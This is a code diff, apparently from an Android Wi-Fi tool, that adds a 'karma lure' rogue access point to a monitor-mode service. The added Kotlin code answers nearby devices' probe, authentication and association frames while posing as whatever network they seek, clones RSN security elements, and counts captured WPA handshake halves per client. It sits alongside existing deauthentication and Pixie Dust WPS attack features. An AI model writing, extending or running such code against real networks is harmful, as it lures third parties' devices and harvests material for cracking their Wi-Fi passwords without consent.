@@ -125,6 +125,10 @@ data class MonitorUiState(
     val harvest: com.whyfi.app.usbmon.MonitorHarvest.HarvestState? = null,
     /** 🪄 The WPS exchange (pixie dust) — phase for the UI, sticky result. */
     val wps: WpsState? = null,
+    val karma: KarmaState? = null,
+    /** The caught pairs' SSIDs keyed by OUR fake BSSID — the lucky shot's
+     *  first salt source (a fake row has no beacon to ask). */
+    val karmaSsids: Map<String, String> = emptyMap(),
 )
 
 /** 🪄 One Pixie-Dust try: the phase for the 🪄 dialog, and the sticky
@@ -136,6 +140,15 @@ data class WpsState(
     val pin: String? = null,
     val psk: String? = null,
     val error: String? = null,
+)
+
+/** 🧲 The karma lure's live state (plan Task 5): who we impersonate, how
+ *  much we caught. [ssid] is the lure in targeted mode, null = any-probe. */
+data class KarmaState(
+    val ssid: String?,
+    val channel: Int,
+    val pairs: Int = 0,
+    val clients: Int = 0,
 )
 
 /** Counts each new radio reading from a pinned transmitter exactly once. */
@@ -1383,6 +1396,118 @@ class ScanForegroundService : Service() {
         _monitorState.update { it.copy(kick = null, harvest = state.copy(result = reason)) }
     }
 
+    // 🧲 Karma lure (plan Task 5): the rogue-AP driver. One active radio op
+    // like wpsStart — replaces a kick/harvest, native refuses wps while
+    // armed. The machine (usbmon/Karma) is pure; this is the drain→machine→
+    // karmaSend loop, 200 ms tick. karmaSend both transmits AND records into
+    // the capture + 🔑 evidence (TX does not loop back over the air).
+    private var karmaJob: kotlinx.coroutines.Job? = null
+    private var karmaOurMacV = ""
+    private val karmaGen = java.util.concurrent.atomic.AtomicLong(0)
+    private var karmaMachine: com.whyfi.app.usbmon.Karma? = null
+
+    fun karmaStart(target: KarmaTarget): Int = synchronized(kickLock) {
+        if (!_monitorState.value.running) return@synchronized -1
+        harvestStop()
+        wpsJob?.cancel()  // its generation guard disarms nothing
+        val gen = karmaGen.incrementAndGet()
+        val our = karmaOurMac()
+        val machine = com.whyfi.app.usbmon.Karma(
+            macBytes(our), target.ssid, target.rsnIes,
+        )
+        val arm = runCatching { UsbMonitorNative.karmaArm(our, target.channel) }.getOrDefault(-1)
+        if (arm != 0) return@synchronized -1
+        karmaMachine = machine
+        logMonitorEvent(KARMA_START_EVENT, "ssid=${target.ssid ?: "*"} channel=${target.channel} our=$our")
+        _monitorState.update {
+            it.copy(karma = KarmaState(target.ssid, target.channel),
+                karmaSsids = if (target.ssid != null) mapOf(our to target.ssid) else emptyMap())
+        }
+        karmaJob = serviceScope.launch(kotlinx.coroutines.Dispatchers.IO) {
+            try {
+                runKarma(gen, our, machine)
+            } finally {
+                if (karmaGen.get() == gen) runCatching { UsbMonitorNative.karmaDisarm() }
+            }
+        }
+        return@synchronized 0
+    }
+
+    fun karmaStop(reason: String = "user") = synchronized(kickLock) {
+        karmaGen.incrementAndGet()
+        val m = karmaMachine
+        karmaJob?.cancel()
+        karmaJob = null
+        karmaMachine = null
+        runCatching { UsbMonitorNative.karmaDisarm() }
+        logMonitorEvent(KARMA_STOP_EVENT, "reason=$reason pairs=${m?.caughtPairs ?: 0} clients=${m?.clients?.size ?: 0}")
+        _monitorState.update { it.copy(karma = null) }
+    }
+
+    private fun karmaOurMac(): String {
+        if (karmaOurMacV.isNotEmpty()) return karmaOurMacV
+        val r = java.security.SecureRandom()
+        karmaOurMacV = (listOf(0x02) + List(5) { r.nextInt(256) })
+            .joinToString(":") { "%02x".format(it) }
+        return karmaOurMacV
+    }
+
+    /** The loop: drain, feed the machine, send its answers, log catches. */
+    private suspend fun runKarma(gen: Long, our: String, machine: com.whyfi.app.usbmon.Karma) {
+        while (kotlinx.coroutines.currentCoroutineContext().isActive && karmaGen.get() == gen) {
+            for ((kind, frame) in karmaDrain()) {
+                val event = when (kind) {
+                    "probe" -> com.whyfi.app.usbmon.Karma.In.Probe(
+                        com.whyfi.app.usbmon.KarmaFrames.transmitter(frame),
+                        com.whyfi.app.usbmon.KarmaFrames.probeSsid(frame))
+                    "auth" -> com.whyfi.app.usbmon.Karma.In.Auth(
+                        com.whyfi.app.usbmon.KarmaFrames.transmitter(frame))
+                    "assoc" -> com.whyfi.app.usbmon.Karma.In.Assoc(
+                        com.whyfi.app.usbmon.KarmaFrames.transmitter(frame),
+                        com.whyfi.app.usbmon.KarmaFrames.assocSsid(frame).ifBlank { null })
+                    "eapol" -> if (com.whyfi.app.usbmon.KarmaFrames.isEapolM2(frame))
+                        com.whyfi.app.usbmon.Karma.In.EapolM2(
+                            com.whyfi.app.usbmon.KarmaFrames.transmitter(frame)) else null
+                    else -> null
+                } ?: continue
+                val before = machine.caughtPairs
+                for (out in machine.on(event)) {
+                    runCatching { UsbMonitorNative.karmaSend(out) }
+                }
+                if (machine.caughtPairs > before) {
+                    val client = com.whyfi.app.usbmon.KarmaFrames.transmitter(frame)
+                    val ssid = machine.ssidOf(client).orEmpty()
+                    logMonitorEvent(KARMA_CLIENT_EVENT, "mac=$client ssid=$ssid pair=${machine.caughtPairs}")
+                    _monitorState.update {
+                        it.copy(
+                            karma = it.karma?.copy(pairs = machine.caughtPairs, clients = machine.clients.size),
+                            karmaSsids = it.karmaSsids + (our to ssid.ifBlank { it.karmaSsids[our].orEmpty() }),
+                        )
+                    }
+                }
+            }
+            kotlinx.coroutines.delay(200)
+        }
+    }
+
+    private fun karmaDrain(): List<Pair<String, ByteArray>> =
+        runCatching { UsbMonitorNative.karmaEvents() }.getOrDefault("")
+            .lineSequence().filter { it.isNotBlank() }.mapNotNull { line ->
+                val i = line.indexOf('\t')
+                if (i <= 0) return@mapNotNull null
+                val hexd = line.substring(i + 1)
+                if (hexd.length % 2 != 0 || hexd.length / 2 < 24) return@mapNotNull null
+                runCatching {
+                    line.substring(0, i) to ByteArray(hexd.length / 2) { j ->
+                        ((Character.digit(hexd[2 * j], 16) shl 4) or Character.digit(hexd[2 * j + 1], 16)).toByte()
+                    }
+                }.getOrNull()
+            }.toList()
+
+    /** The lure's target: the AP row's facts (targeted) or the any-probe
+     *  defaults. [rsnIes] maps observed SSIDs to cloned RSN IEs. */
+    data class KarmaTarget(val ssid: String?, val channel: Int, val rsnIes: Map<String, ByteArray> = emptyMap())
+
     // 🪄 Pixie dust (plan Task 6): the association + EAP-WSC exchange driver.
     // One active radio op: wpsStart replaces a kick/harvest, and native
     // refuses kickStart while armed (the review discipline).
@@ -1883,6 +2008,9 @@ class ScanForegroundService : Service() {
 
         /** Mission log line for a continuous kick going live. */
         const val KICK_START_EVENT = "kick_start"
+        const val KARMA_START_EVENT = "karma_start"
+        const val KARMA_STOP_EVENT = "karma_stop"
+        const val KARMA_CLIENT_EVENT = "karma_client"
 
         /** Mission log line for a continuous kick ending (user stop or the capture's end). */
         const val KICK_STOP_EVENT = "kick_stop"
